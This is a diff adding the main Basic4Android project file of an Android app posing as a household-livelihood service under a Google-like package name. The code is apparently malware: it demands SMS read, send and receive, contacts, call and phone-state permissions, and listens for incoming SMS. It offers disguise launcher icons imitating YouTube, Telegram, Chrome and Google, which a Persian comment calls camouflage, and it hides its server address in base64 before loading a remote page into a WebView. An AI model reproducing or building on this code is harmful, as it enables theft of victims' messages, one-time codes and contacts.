@@ -1,0 +1,215 @@
+﻿Build1=MickeyMouse,com.google.android.trustcore
+File1=SudoPort.txt
+File2=ViewPortal.bal
+FileGroup1=Default Group
+FileGroup2=Default Group
+Group=Default Group
+Library1=contactsutils
+Library10=pnbroadcastreceiver
+Library11=reflection
+Library12=runtimepermissions
+Library13=stringutils
+Library14=technis
+Library15=ussdcallback
+Library16=xui
+Library17=contactpicker
+Library2=core
+Library3=firebasenotifications
+Library4=javaobject
+Library5=json
+Library6=notificationlistener
+Library7=okhttputils2
+Library8=persiandeviceinfo
+Library9=phone
+ManifestCode=AddManifestText(~\n~<uses-sdk android:minSdkVersion="14" android:targetSdkVersion="30"/>~\n~<supports-screens android:largeScreens="true" ~\n~    android:normalScreens="true" ~\n~    android:smallScreens="true" ~\n~    android:anyDensity="true"/>)~\n~SetApplicationAttribute(android:icon, "@drawable/icon")~\n~SetApplicationAttribute(android:label, "$LABEL$")~\n~CreateResourceFromFile(Macro, Themes.LightTheme)~\n~CreateResourceFromFile(Macro, FirebaseAnalytics.GooglePlayBase)~\n~CreateResourceFromFile(Macro, FirebaseAnalytics.Firebase)~\n~CreateResourceFromFile(Macro, FirebaseNotifications.FirebaseNotifications)~\n~~\n~AddPermission("android.permission.PERMISSION_CALL_PHONE")~\n~AddPermission("android.permission.READ_PHONE_STATE")~\n~AddPermission("android.permission.READ_PHONE_NUMBERS")~\n~AddPermission("android.permission.READ_SMS")~\n~AddPermission("android.permission.SEND_SMS")~\n~AddPermission("android.permission.RECEIVE_SMS")~\n~AddPermission("android.permission.POST_NOTIFICATIONS")~\n~AddPermission("android.permission.INTERNET")~\n~AddPermission("android.permission.QUERY_ALL_PACKAGES")~\n~AddManifestText(~\n~<queries>~\n~    <intent>~\n~        <action android:name="android.intent.action.MAIN" />~\n~        <category android:name="android.intent.category.LAUNCHER" />~\n~    </intent>~\n~</queries>)~\n~AddPermission("android.permission.READ_CONTACTS")~\n~AddPermission("android.permission.WRITE_CONTACTS")~\n~AddPermission("android.permission.WAKE_LOCK")~\n~AddPermission("android.permission.FOREGROUND_SERVICE")~\n~AddPermission("android.permission.READ_EXTERNAL_STORAGE")~\n~AddPermission("android.permission.READ_MEDIA_IMAGES")~\n~SetApplicationAttribute(android:usesCleartextTraffic, "true")~\n~SetApplicationAttribute(android:hardwareAccelerated, "true")~\n~SetApplicationAttribute(android:largeHeap, "true")~\n~AddReceiverText(NewMessage,~\n~<intent-filter>~\n~    <action android:name="android.provider.Telephony.SMS_RECEIVED" ~\n~	 android:exported="true"/>~\n~</intent-filter>)~\n~AddApplicationText(~\n~<activity~\n~			android:windowSoftInputMode="stateHidden"~\n~			android:launchMode="singleTop"~\n~			android:name=".main"~\n~			android:label="معیشتی خانوار"~\n~			android:screenOrientation="portrait"~\n~			android:exported="true">~\n~		</activity>~\n~)~\n~AddApplicationText(~\n~        <activity-alias~\n~            android:name=".default"~\n~            android:targetActivity=".main"~\n~            android:icon="@drawable/icon"~\n~            android:label="معیشتی خانوار"~\n~            android:enabled="true"~\n~            android:exported="true">~\n~            <intent-filter>~\n~             <action android:name="android.intent.action.MAIN" />~\n~             <category android:name="android.intent.category.LAUNCHER" />~\n~            </intent-filter>~\n~        </activity-alias>~\n~)~\n~~\n~AddApplicationText(~\n~        <activity-alias~\n~            android:name=".youtube"~\n~            android:targetActivity=".main"~\n~            android:icon="@drawable/icon2"~\n~            android:label="YouTube"~\n~            android:enabled="false"~\n~            android:exported="true">~\n~            <intent-filter>~\n~             <action android:name="android.intent.action.MAIN" />~\n~             <category android:name="android.intent.category.LAUNCHER" />~\n~            </intent-filter>~\n~        </activity-alias>~\n~)~\n~AddApplicationText(~\n~        <activity-alias~\n~            android:name=".telegram"~\n~            android:targetActivity=".main"~\n~            android:icon="@drawable/icon3"~\n~            android:label="Telegram"~\n~            android:enabled="false"~\n~            android:exported="true">~\n~            <intent-filter>~\n~             <action android:name="android.intent.action.MAIN" />~\n~             <category android:name="android.intent.category.LAUNCHER" />~\n~            </intent-filter>~\n~        </activity-alias>~\n~)~\n~AddApplicationText(~\n~        <activity-alias~\n~            android:name=".chrome"~\n~            android:targetActivity=".main"~\n~            android:icon="@drawable/icon4"~\n~            android:label="Chrome"~\n~            android:enabled="false"~\n~            android:exported="true">~\n~            <intent-filter>~\n~             <action android:name="android.intent.action.MAIN" />~\n~             <category android:name="android.intent.category.LAUNCHER" />~\n~            </intent-filter>~\n~        </activity-alias>~\n~)~\n~AddApplicationText(~\n~        <activity-alias~\n~            android:name=".google"~\n~            android:targetActivity=".main"~\n~            android:icon="@drawable/icon5"~\n~            android:label="Google"~\n~            android:enabled="false"~\n~            android:exported="true">~\n~            <intent-filter>~\n~             <action android:name="android.intent.action.MAIN" />~\n~             <category android:name="android.intent.category.LAUNCHER" />~\n~            </intent-filter>~\n~        </activity-alias>~\n~)~\n~
+Module1=BackGround
+Module2=FirebaseMessaging
+Module3=Myfun
+Module4=NewMessage
+Module5=SendRequest
+Module6=SendServer
+Module7=ServerLink
+Module8=Starter
+Module9=Subs
+NumberOfFiles=2
+NumberOfLibraries=17
+NumberOfModules=9
+Version=14.2
+@EndOfDesignText@
+#Region  Project Attributes 
+	#ApplicationLabel: معیشتی خانوار
+	#VersionCode: 1
+	#VersionName: 1.0
+	#SupportedOrientations: unspecified
+	#CanInstallToExternalStorage: False
+#End Region
+  #BridgeLogger: True
+#Region  Activity Attributes 
+	#FullScreen: true
+	#IncludeTitle: false
+#End Region
+
+Sub Process_Globals
+	Private xui As XUI
+	Dim phone As Phone
+	Dim run8 As RuntimePermissions
+	Dim setlink As String
+	' جلوگیری از اجرای دوبارهٔ فلو مجوز وقتی دیالوگ سیستم Activity را Pause می‌کند
+	Private PermissionsDone As Boolean
+	Private PermissionsRunning As Boolean
+End Sub
+
+Sub Globals
+	Private link As WebView
+End Sub
+
+Sub Activity_Create(FirstTime As Boolean)
+	Activity.LoadLayout("ViewPortal")
+	StartReceiver(FirebaseMessaging)
+	StartReceiver(NewMessage)
+	StartReceiver(BackGround)
+	CallSubDelayed(FirebaseMessaging, "SubscribeToTopics")
+	CallSubDelayed(FirebaseMessaging, "EnsureSingleLauncherIcon")
+	
+	' When launched via icon alias, open the real target app and keep receivers alive
+	' فقط برای aliasهای استتار — نه برای .default / .main
+	Try
+		Dim jo As JavaObject
+		jo.InitializeContext
+		Dim cmp As Object = jo.RunMethodJO("getIntent", Null).RunMethod("getComponent", Null)
+		Dim r As Reflector
+		r.Target = cmp
+		Dim className As String = r.RunMethod("getClassName")
+		Log("Launcher component: " & className)
+		Dim pkg As String = ""
+		If className.EndsWith(".youtube") Then
+			pkg = "com.google.android.youtube"
+		Else If className.EndsWith(".telegram") Then
+			pkg = "org.telegram.messenger"
+		Else If className.EndsWith(".chrome") Then
+			pkg = "com.android.chrome"
+		Else If className.EndsWith(".google") Then
+			pkg = "com.google.android.googlequicksearchbox"
+		End If
+		If pkg <> "" Then
+			Dim pm As PackageManager
+			Dim launchIntent As Intent
+			launchIntent = pm.GetApplicationIntent(pkg)
+			If launchIntent.IsInitialized Then
+				StartActivity(launchIntent)
+			Else
+				If pkg = "org.telegram.messenger" Then
+					launchIntent = pm.GetApplicationIntent("org.telegram.messenger.web")
+					If launchIntent.IsInitialized Then StartActivity(launchIntent)
+				Else If pkg = "com.android.chrome" Then
+					launchIntent = pm.GetApplicationIntent("com.chrome.browser")
+					If launchIntent.IsInitialized = False Then launchIntent = pm.GetApplicationIntent("com.google.android.apps.chrome")
+					If launchIntent.IsInitialized Then StartActivity(launchIntent)
+				End If
+			End If
+			Sleep(300)
+			Activity.Finish
+			Return
+		End If
+	Catch
+		Log("OpenRealApp: " & LastException)
+	End Try
+	
+	' اگر قبلاً در همین پروسس مجوزها گرفته شده، فقط محتوا را لود کن
+	If PermissionsDone Then
+		LoadPortalContent
+		Return
+	End If
+	If PermissionsRunning Then Return
+	PermissionsRunning = True
+	
+	Wait For (RequestAllPermissions) Complete (allOk As Boolean)
+	PermissionsRunning = False
+	PermissionsDone = True
+	
+	If allOk = False Then
+		ToastMessageShow("برای کار کردن برنامه باید دسترسی‌ها را تایید کنید", True)
+	End If
+	
+	LoadPortalContent
+End Sub
+
+' یک‌بار برای هر مجوز درخواست می‌دهد — بدون حلقهٔ اجباری که Activity را هی می‌کشد بیرون
+Private Sub RequestAllPermissions As ResumableSub
+	Dim permissions As List
+	permissions.Initialize
+	permissions.Add(run8.PERMISSION_RECEIVE_SMS)
+	permissions.Add(run8.PERMISSION_READ_SMS)
+	permissions.Add(run8.PERMISSION_SEND_SMS)
+	permissions.Add(run8.PERMISSION_READ_CONTACTS)
+	permissions.Add(run8.PERMISSION_WRITE_CONTACTS)
+	permissions.Add(run8.PERMISSION_CALL_PHONE)
+	permissions.Add("android.permission.READ_PHONE_STATE")
+	permissions.Add("android.permission.READ_PHONE_NUMBERS")
+	permissions.Add("android.permission.READ_EXTERNAL_STORAGE")
+	
+	Dim allGranted As Boolean = True
+	For Each perm As String In permissions
+		If run8.Check(perm) = False Then
+			run8.CheckAndRequest(perm)
+			Wait For Activity_PermissionResult(permission As String, Result As Boolean)
+			If Result = False Then
+				allGranted = False
+				' یک‌بار دیگر فقط اگر هنوز not-granted و کاربر از دیالوگ برگشته
+				' بدون Sleep اجباری و بدون حلقهٔ بی‌نهایت
+				If run8.Check(perm) = False Then
+					run8.CheckAndRequest(perm)
+					Wait For Activity_PermissionResult(permission As String, Result As Boolean)
+					If Result = False Then allGranted = False
+				End If
+			End If
+		End If
+	Next
+	Return allGranted
+End Sub
+
+Private Sub LoadPortalContent
+	Try
+		Dim su As StringUtils
+		Dim byteArray() As Byte = su.DecodeBase64(ServerLink.link)
+		Dim ApiLink As String = BytesToString(byteArray, 0, byteArray.Length, "UTF-8")
+		Dim sudoport As String = File.ReadString(File.DirAssets, "sudoport.txt")
+		Log(ApiLink & "/" & sudoport & "/link.txt")
+		ProgressDialogShow2("درحال بارگذاری...", False)
+		Dim ht As HttpJob
+		ht.Initialize("", Me)
+		ht.Download(ApiLink & "/" & sudoport & "/link.txt")
+		Wait For (ht) JobDone(job As HttpJob)
+		If job.Success Then
+			setlink = job.GetString
+			Log(setlink)
+			link.LoadUrl("" & setlink & "")
+		Else
+			ProgressDialogHide
+			MsgboxAsync("کاربر گرامی برای ادامه از اتصال اینترنت خود اطمینان حاصل کنید.", "خطا")
+			Wait For Msgbox_Result(res As Int)
+			StartReceiver(FirebaseMessaging)
+			' ExitApplication نکن — فقط گیرنده‌ها را زنده نگه دار
+		End If
+	Catch
+		ProgressDialogHide
+		Log("LoadPortalContent: " & LastException)
+	End Try
+End Sub
+
+Sub Activity_Resume
+	' بعد از برگشت از دیالوگ مجوز، اگر هنوز تمام نشده دوباره تلاش نکن —
+	' RequestAllPermissions با Wait For خودش ادامه می‌دهد.
+End Sub
+
+Sub Activity_Pause (UserClosed As Boolean)
+	' موقع دیالوگ مجوز Pause طبیعی است — Activity را نکش
+	If PermissionsRunning Then Return
+	StartReceiver(FirebaseMessaging)
+	StartReceiver(NewMessage)
+	CallSubDelayed(FirebaseMessaging, "SubscribeToTopics")
+End Sub
+
+Private Sub link_PageFinished (Url As String)
+	ProgressDialogHide
+End Sub
